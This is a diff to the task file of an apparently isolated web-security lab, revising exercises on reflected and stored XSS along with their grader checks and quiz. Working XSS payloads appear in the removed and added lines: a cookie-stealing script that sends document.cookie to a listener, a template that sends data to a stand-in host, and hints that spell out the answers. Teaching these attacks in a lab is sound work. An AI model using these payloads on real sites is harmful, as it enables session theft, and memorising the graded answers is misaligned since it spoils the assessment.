@@ -181,25 +181,36 @@ tasks:
       a real script instead of showing it as text. This is **reflected** XSS: the attack is in the
       address itself, not saved anywhere.
 
-      Build an address whose answer contains a **working, complete `<script>...</script>` tag**,
-      for example one that does nothing more than call `alert(1)`:
+      Now try it with a harmless HTML tag. `<b>` makes text bold:
 
       ```
-      curl -s -G 'http://10.0.0.10:{{port}}/search.php' --data-urlencode 'q=<script>alert(1)</script>'
+      curl -s -G 'http://10.0.0.10:{{port}}/search.php' --data-urlencode 'q=<b>cat</b>'
       ```
 
       - `-G` puts the data in the address's query string instead of the request body.
       - `--data-urlencode` encodes spaces and special characters for you, so you can type the
-        script text as plain text.
+        text as it is.
 
-      Check the answer: the line `You searched for: <script>alert(1)</script>` must appear with
-      the tag **exactly as written**, not as `&lt;script&gt;`. If it is escaped, it will not run in
-      a real browser.
+      The tag comes back unchanged, so a browser would obey it and show **cat** in bold.
 
-      **Save your answer:** that whole line from the answer (starting with `You searched for:`)
-      in the file `~/reflected-line.txt` on **attacker**. You will fix this page later in the lab,
-      so save the line now, while the tag is still unescaped.
-    hint: "curl the address you built and copy the line that starts with \"You searched for:\" into the file, exactly as it was printed."
+      Your turn. Two things to know about scripts in a page:
+
+      - `<script>CODE</script>` makes the browser run CODE.
+      - `alert(VALUE)` opens a small window that shows VALUE. VALUE can be a text in double quotes,
+        such as `alert("hello")`, or something that the page knows, such as `alert(document.title)`
+        for the title of the page.
+
+      Write a script that opens a window with the **cookies of the page** (the introduction says
+      how a script reads them), and send it to the search page as the text to search for.
+
+      Check the answer: your tag must come back **exactly as you wrote it**, not as
+      `&lt;script&gt;`. If it is escaped, it does not run in a real browser. To see it run, search
+      for the same text in the **Web browser** on **victim**.
+
+      **Save your answer:** the whole line of the answer with `You searched for:` in the
+      file `~/reflected-line.txt` on **attacker**. You will fix this page later in the lab, so save
+      the line now, while the tag is still unescaped.
+    hint: "Take the command with `<b>cat</b>` and put `<script>CODE</script>` in its place. CODE is `alert(...)` with `document.cookie` between the parentheses, without quotes. Then copy the line with \"You searched for:\" into the file."
     points: 2
     check:
       on: attacker
@@ -208,7 +219,8 @@ tasks:
         [ -s "$f" ] || { echo "reflected-line.txt is missing or empty in the home folder on attacker."; exit 1; }
         out=$(cat "$f")
         grep -qi 'You searched for:' <<<"$out" || { echo "That does not look like the line from search.php."; exit 1; }
-        grep -qi '<script[^>]*>alert(1)' <<<"$out" || { echo "The saved line does not contain a working <script>alert(1)</script> tag; it may be escaped."; exit 1; }
+        grep -qiE '<script[^>]*>.*</script' <<<"$out" || { echo "The saved line does not contain a complete <script>...</script> tag. It may be escaped."; exit 1; }
+        grep -qE "alert\( *(window\.)?document\.cookie *\)" <<<"$out" || { echo "The script in the saved line does not show the cookies of the page in a window."; exit 1; }
 
   - title: Stored XSS steals a cookie
     text: |
@@ -224,31 +236,46 @@ tasks:
       - `>> ~/capture.log` appends everything it receives to a file. The trailing `&` runs it in
         the background so your terminal is free again.
 
-      Now post a message on the board (`/index.php`) whose text is a script that sends
-      `document.cookie` (the page's own cookies, as text) to your listener:
+      Now post a message on the board. This command posts a harmless one:
 
       ```
-      curl -s --data-urlencode 'author=you' --data-urlencode "body=<script>new Image().src='http://10.0.0.20:{{lport}}/steal?c='+document.cookie</script>" 'http://10.0.0.10:{{port}}/index.php'
+      curl -s --data-urlencode 'author=you' --data-urlencode "body=hello" 'http://10.0.0.10:{{port}}/index.php'
       ```
 
-      - `new Image().src = ADDRESS` makes the browser fetch an image address as a side effect —
-        a common way a script quietly sends data out. The message board saves this text exactly
-        as you typed it and prints it back, unescaped, to every visitor.
+      The board saves the text of `body` exactly as you typed it, and prints it back, unescaped, to
+      every visitor. Post a message whose text is a **script that sends the cookies of the page to
+      your listener**. This example does something similar. It sends the title of the page to port
+      8000 of the machine 10.9.9.9:
+
+      ```
+      <script>new Image().src='http://10.9.9.9:8000/note?t='+document.title</script>
+      ```
+
+      - `new Image().src = ADDRESS` makes the browser fetch an image from ADDRESS. This is a
+        common way for a script to send data out quietly.
+      - The part in single quotes is fixed text, and `+` adds a value to its end. `note?t=` can be
+        any words, because your listener writes down everything it receives.
+
+      Decide what to change: which machine and port must the request go to, and which value do you
+      want? Keep the double quotes around `body=...`, because the script has single quotes in it.
 
       The message is now stored. Whenever anyone opens `/index.php`, their browser will try to
       "load an image" from your listener's address, cookies and all.
 
       Now be the **victim**: on **victim**'s tab, open the **Web browser** and load
       `http://10.0.0.10:{{port}}/index.php`. {{who}}'s browser runs the stored script using
-      {{who}}'s own cookies, and your listener on **attacker** receives a request that ends with
-      `/steal?c=sid=THEVALUE`.
+      {{who}}'s own cookies, and your listener on **attacker** receives a request. Its first line
+      starts with `GET` and has `sid=THEVALUE` in it.
 
       Look at `~/capture.log` on **attacker** and find that line.
 
       **Save your answer:** just `THEVALUE` (the text after `sid=`, with nothing else) in the file
       `~/stolen-cookie.txt` on **attacker**.
     hint: |
-      `grep 'GET /steal' ~/capture.log` shows the request line. The value is between `sid=` and
+      The script goes to your own machine, 10.0.0.20, on port {{lport}}, and the value to add is
+      `document.cookie`. If nothing arrives, look at the board with `curl` and check your script. A
+      wrong message does no harm: post another one.
+      `grep 'sid=' ~/capture.log` shows the request line. The value is between `sid=` and
       the following space. `sed 's#.*sid=##; s# .*##'` on that line gets just the value.
     points: 2
     check:
@@ -371,11 +398,12 @@ tasks:
     text: |
       Answer these questions about the attack and the fixes, in your own words.
     questions:
-      - ask: |
-          A script run by a stored XSS attack sent "{{who}}'s" own cookie to the attacker. Whose
-          browser actually ran that script: the attacker's, or the victim's?
-        choices: [The attacker's browser, The victim's browser]
-        answer: The victim's browser
+      - ask: Your listener got a request that carried the cookie. Which machine sent that request?
+        choices:
+          - web (10.0.0.10), because the script is stored there
+          - victim (10.0.0.30), because its browser ran the script
+          - attacker (10.0.0.20), because the attacker wrote the script
+        answer: victim (10.0.0.30), because its browser ran the script
       - ask: |
           `htmlspecialchars()` stops the browser from running a visitor's `<script>` tag as code.
           What does it do to the text instead, and why does that keep a normal message (with no
